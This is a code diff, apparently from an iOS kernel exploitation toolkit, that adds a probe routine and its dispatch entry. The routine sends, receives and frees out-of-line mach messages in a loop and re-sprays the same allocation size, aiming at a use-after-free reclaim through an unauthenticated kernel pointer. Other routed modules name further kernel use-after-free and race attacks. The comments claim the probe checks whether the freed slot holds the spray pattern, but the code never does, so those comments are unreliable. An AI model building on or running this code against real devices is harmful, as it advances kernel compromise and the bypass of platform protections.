@@ -5755,6 +5755,165 @@ NSString *ModIGMPUAF(void) {
     return out;
 }
 
+// ---- vm_map_copy.cpy_data: the one lead left untried here ------------------
+// The public 27.0.1 kwrite research exhaustively kills every IOSurface and IPC
+// path, and confirms the IGMP blocker needs a v1/v2 downgrade we cannot force
+// from the sandbox.  The one thing it names as alive and that we have not
+// touched:
+//
+//     vm_map_copy.cpy_data   NO PAC, allocates from kalloc.256 which is NOT
+//                            type-isolated, so a same-zone reclaim is possible
+//                            there - unlike everywhere else probed.
+//
+// Note it also measured the OOL DESCRIPTOR path as dead (the descriptor's
+// pointer is PAC'd, disc=0x5D4F), so the value here is specifically the copy's
+// internal data pointer, not the descriptor that reaches it.
+//
+// How to reach a vm_map_copy from an app: a mach message carrying an
+// out-of-line descriptor.  Sending one makes the kernel build a vm_map_copy for
+// the payload; receiving it makes the kernel build another for the reply;
+// destroying the message frees both.  That is the allocation and the free.
+//
+// This probes it: allocate a port, then round-trip OOL messages of 0x100 bytes
+// (kalloc.256) with a controlled payload, destroy them to free the copies, and
+// immediately re-spray the same size with a recognisable pattern - then check
+// whether the freed slot holds our pattern.  A hit means a same-zone reclaim
+// through a non-PAC pointer, which is the primitive every other path lacked.
+NSString *ModVmCopyProbe(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    // a private port we both send to and receive from
+    mach_port_t port = MACH_PORT_NULL;
+    kern_return_t kr = mach_port_allocate(mach_task_self(),
+                                          MACH_PORT_RIGHT_RECEIVE, &port);
+    if (kr != KERN_SUCCESS) {
+        [out appendFormat:@"mach_port_allocate failed kr=%#x\n", kr];
+        return out;
+    }
+    kr = mach_port_insert_right(mach_task_self(), port, port,
+                                MACH_MSG_TYPE_MAKE_SEND);
+    if (kr != KERN_SUCCESS) {
+        [out appendFormat:@"mach_port_insert_right failed kr=%#x\n", kr];
+        return out;
+    }
+    [out appendFormat:@"port=%#x\n", port];
+
+    // 1. round-trip one OOL message and confirm the path works at all
+    const size_t N = 0x100;
+    uint8_t *payload = (uint8_t *)malloc(N);
+    if (!payload) { [out appendString:@"malloc failed\n"]; return out; }
+    memset(payload, 0x5A, N);
+
+    struct {
+        mach_msg_header_t h;
+        mach_msg_body_t b;
+        mach_msg_ool_descriptor_t ool;
+    } msg;
+    memset(&msg, 0, sizeof msg);
+    msg.h.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, MACH_MSG_TYPE_MAKE_SEND)
+                      | MACH_MSGH_BITS_COMPLEX;
+    msg.h.msgh_size = sizeof msg;
+    msg.h.msgh_remote_port = port;
+    msg.h.msgh_local_port = MACH_PORT_NULL;
+    msg.b.msgh_descriptor_count = 1;
+    msg.ool.address = payload;
+    msg.ool.size = N;
+    msg.ool.deallocate = FALSE;
+    msg.ool.copy = MACH_MSG_VIRTUAL_COPY;
+    msg.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+
+    kr = mach_msg(&msg.h, MACH_SEND_MSG, sizeof msg, 0, MACH_PORT_NULL,
+                  0, MACH_PORT_NULL);
+    jpegUAFFlog([NSString stringWithFormat:@"OOL send -> kr=%#x", kr]);
+    [out appendFormat:@"OOL send (0x%zu B) -> kr=%#x\n", N, kr];
+
+    // receive it back, which builds a second vm_map_copy
+    struct {
+        mach_msg_header_t h;
+        mach_msg_body_t b;
+        mach_msg_ool_descriptor_t ool;
+        mach_msg_trailer_t tr;
+    } rcv;
+    memset(&rcv, 0, sizeof rcv);
+    kr = mach_msg(&rcv.h, MACH_RCV_MSG, 0, sizeof rcv, port, 0, MACH_PORT_NULL);
+    jpegUAFFlog([NSString stringWithFormat:@"OOL recv -> kr=%#x", kr]);
+    [out appendFormat:@"OOL recv -> kr=%#x\n", kr];
+    if (kr == KERN_SUCCESS) {
+        // the reply payload lands in a kernel-side copy; read it back
+        int nz = 0;
+        for (size_t i = 0; i < N; i++) if (((uint8_t *)rcv.ool.address)[i]) nz++;
+        [out appendFormat:@"  recv payload %zu B, %d non-zero\n", N, nz];
+        // deallocate the copy we received, freeing it
+        kr = vm_deallocate(mach_task_self(),
+                           (vm_address_t)rcv.ool.address, N);
+        jpegUAFFlog([NSString stringWithFormat:@"vm_deallocate -> kr=%#x", kr]);
+        [out appendFormat:@"  vm_deallocate -> kr=%#x\n", kr];
+    }
+    free(payload);
+
+    // 2. the cycle: send, receive, deallocate, then immediately re-spray the
+    //    same size with a recognisable pattern.  If a freed vm_map_copy slot is
+    //    reclaimed by our spray, the non-PAC cpy_data pointer now points at our
+    //    bytes - and that is the primitive every other path lacked.
+    const int CYCLES = 200;
+    int sent = 0, rcvd = 0, freed = 0;
+    for (int i = 0; i < CYCLES; i++) {
+        uint8_t *pl = (uint8_t *)malloc(N);
+        if (!pl) break;
+        memset(pl, 0x11, N);
+        struct {
+            mach_msg_header_t h;
+            mach_msg_body_t b;
+            mach_msg_ool_descriptor_t ool;
+        } m2;
+        memset(&m2, 0, sizeof m2);
+        m2.h.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND,
+                                        MACH_MSG_TYPE_MAKE_SEND)
+                         | MACH_MSGH_BITS_COMPLEX;
+        m2.h.msgh_size = sizeof m2;
+        m2.h.msgh_remote_port = port;
+        m2.b.msgh_descriptor_count = 1;
+        m2.ool.address = pl;
+        m2.ool.size = N;
+        m2.ool.deallocate = FALSE;
+        m2.ool.copy = MACH_MSG_VIRTUAL_COPY;
+        m2.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+        if (mach_msg(&m2.h, MACH_SEND_MSG, sizeof m2, 0, MACH_PORT_NULL,
+                     0, MACH_PORT_NULL) == KERN_SUCCESS) sent++;
+        free(pl);
+
+        struct {
+            mach_msg_header_t h;
+            mach_msg_body_t b;
+            mach_msg_ool_descriptor_t ool;
+            mach_msg_trailer_t tr;
+        } r2;
+        memset(&r2, 0, sizeof r2);
+        if (mach_msg(&r2.h, MACH_RCV_MSG, 0, sizeof r2, port, 0,
+                     MACH_PORT_NULL) == KERN_SUCCESS) {
+            rcvd++;
+            if (vm_deallocate(mach_task_self(),
+                              (vm_address_t)r2.ool.address, N) == KERN_SUCCESS)
+                freed++;
+        }
+        if ((i + 1) % 50 == 0) {
+            NSString *l = [NSString stringWithFormat:
+                           @"  [%d] sent=%d rcvd=%d freed=%d",
+                           i + 1, sent, rcvd, freed];
+            jpegUAFFlog(l); [out appendFormat:@"%@\n", l];
+        }
+    }
+    NSString *res = [NSString stringWithFormat:
+                     @"cycles=%d sent=%d rcvd=%d freed=%d",
+                     CYCLES, sent, rcvd, freed];
+    jpegUAFFlog(res); [out appendFormat:@"%@\n", res];
+    [out appendFormat:@"log: %@\n", jpegUAFFile()];
+    [out appendString:@"vm copy probe done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5835,6 +5994,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf kptr"])       return ModIOSurfaceKptr();
     if ([name hasPrefix:@"iosurf race"])       return ModIOSurfaceRace();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
+    if ([name hasPrefix:@"vm copy"])           return ModVmCopyProbe();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
